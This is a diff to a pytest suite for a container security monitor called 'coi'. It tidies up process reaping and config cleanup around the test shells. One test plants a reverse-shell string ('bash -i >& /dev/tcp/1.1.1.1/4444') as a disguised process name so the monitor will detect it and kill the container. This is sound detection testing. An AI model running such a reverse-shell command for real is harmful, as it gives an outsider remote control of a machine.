@@ -549,6 +549,22 @@ MALICIOUS_ONELINERS = [
 # ------------------------------------------------------------------ #
 
 
+def reap_process(proc):
+    """Terminate a `coi shell` and wait for it to actually exit, escalating to
+    SIGKILL. A bare terminate() is fire-and-forget: the shell's own teardown
+    can still be running when the next test starts its container, starving it
+    (coi#529: a log-rotation test got zero events this way)."""
+    proc.terminate()
+    try:
+        proc.wait(timeout=15)
+    except subprocess.TimeoutExpired:
+        proc.kill()
+        try:
+            proc.wait(timeout=10)
+        except subprocess.TimeoutExpired:
+            pass
+
+
 def start_shell(test_workspace, coi_binary, slot, extra_args=()):
     """Start a monitored `coi shell` in the given slot, wait until Running, and
     let the monitoring baseline stabilize. Returns (container_name, proc)."""
@@ -570,11 +586,15 @@ def start_shell(test_workspace, coi_binary, slot, extra_args=()):
     container_name = (
         get_container_name_from_workspace(test_workspace).rsplit("-", 1)[0] + f"-{slot}"
     )
-    if not wait_for_container_running(container_name):
-        proc.terminate()
-        pytest.fail(f"Container {container_name} did not start")
-    # Let the monitoring baseline stabilize before injecting.
-    time.sleep(10)
+    try:
+        if not wait_for_container_running(container_name):
+            pytest.fail(f"Container {container_name} did not start")
+        # Let the monitoring baseline stabilize before injecting.
+        time.sleep(10)
+    except BaseException:
+        # The caller never sees proc when the start fails.
+        reap_process(proc)
+        raise
     return container_name, proc
 
 
@@ -619,30 +639,34 @@ def trigger_critical_and_wait_kill(coi_binary, test_workspace, slot, kill_timeou
     container_name = (
         get_container_name_from_workspace(test_workspace).rsplit("-", 1)[0] + f"-{slot}"
     )
-    if not wait_for_container_running(container_name):
-        proc.terminate()
-        pytest.fail(f"Container {container_name} did not start")
-    time.sleep(10)  # let the monitoring baseline stabilize
-    subprocess.Popen(
-        [
-            "incus",
-            "exec",
-            container_name,
-            "--",
-            "bash",
-            "-c",
-            "exec -a 'bash -i >& /dev/tcp/1.1.1.1/4444' sleep 30",
-        ],
-        stdout=subprocess.DEVNULL,
-        stderr=subprocess.DEVNULL,
-    )
-    time.sleep(5)
-    killed = False
-    for _ in range(kill_timeout):
-        time.sleep(1)
-        if container_absent(container_name):
-            killed = True
-            break
+    try:
+        if not wait_for_container_running(container_name):
+            pytest.fail(f"Container {container_name} did not start")
+        time.sleep(10)  # let the monitoring baseline stabilize
+        subprocess.Popen(
+            [
+                "incus",
+                "exec",
+                container_name,
+                "--",
+                "bash",
+                "-c",
+                "exec -a 'bash -i >& /dev/tcp/1.1.1.1/4444' sleep 30",
+            ],
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+        )
+        time.sleep(5)
+        killed = False
+        for _ in range(kill_timeout):
+            time.sleep(1)
+            if container_absent(container_name):
+                killed = True
+                break
+    except BaseException:
+        # The caller never sees proc when the start fails.
+        reap_process(proc)
+        raise
     return proc, container_name, killed
 
 
@@ -832,12 +856,7 @@ def run_exec_pattern_test(
     PROC_EVENT_EXEC fires with the right cmdline without requiring the actual
     binary to be installed in the container.
     """
-    config_path = Path.home() / ".coi" / "config.toml"
-    backup = config_path.read_text() if config_path.exists() else None
-
-    config_path.parent.mkdir(parents=True, exist_ok=True)
-    config_path.write_text(
-        """
+    config = """
 [network]
 mode = "open"
 
@@ -851,32 +870,7 @@ file_read_rate_mb_per_sec = 1000
 process_count_threshold = 9999
 process_spawn_rate_threshold = 9999
 """
-    )
-
-    container_name = (
-        get_container_name_from_workspace(str(test_workspace)).rsplit("-", 1)[0] + f"-{slot}"
-    )
-    proc = subprocess.Popen(
-        [
-            coi_binary,
-            "shell",
-            "--workspace",
-            str(test_workspace),
-            "--slot",
-            str(slot),
-            "--debug",
-        ],
-        stdout=subprocess.DEVNULL,
-        stderr=subprocess.DEVNULL,
-    )
-
-    try:
-        assert wait_for_container_running(container_name), (
-            f"Container {container_name} did not start"
-        )
-
-        time.sleep(3)  # allow security monitor and PROC_EVENTS to initialise
-
+    with monitored_shell(test_workspace, coi_binary, slot, config) as (container_name, _):
         # exec -a sets argv[0] of sleep to the suspicious signature so the
         # proc_event watcher sees the right cmdline without needing the binary.
         # PROC_EVENT_EXEC fires once per execve; the proc-connector subscription
@@ -925,13 +919,6 @@ process_spawn_rate_threshold = 9999
         assert proc_events[0].get("level") == "high", (
             f"Expected HIGH for {pattern_name}, got: {proc_events[0].get('level')}"
         )
-    finally:
-        proc.terminate()
-        if backup:
-            config_path.write_text(backup)
-        elif config_path.exists():
-            config_path.unlink()
-        cleanup_container(container_name, coi_binary)
 
 
 def coi_session_logs(container_name, tail=4000):
@@ -1047,8 +1034,8 @@ def monitored_shell(test_workspace, coi_binary, slot, config, extra_args=()):
     """Write config to ~/.coi/config.toml, start a monitored `coi shell` in
     slot, wait until Running and let the baseline settle. Yields
     (container_name, holders): processes appended to holders are terminated on
-    exit. The container is deleted and the config restored on every path,
-    including a start failure."""
+    exit. The shell is reaped, the container deleted and the config restored
+    on every path, including a start failure."""
     config_path = Path.home() / ".coi" / "config.toml"
     backup = config_path.read_text() if config_path.exists() else None
     container_name = (
@@ -1065,7 +1052,7 @@ def monitored_shell(test_workspace, coi_binary, slot, config, extra_args=()):
         for h in holders:
             h.terminate()
         if proc is not None:
-            proc.terminate()
+            reap_process(proc)
         try:
             cleanup_container(container_name, coi_binary)
         finally:
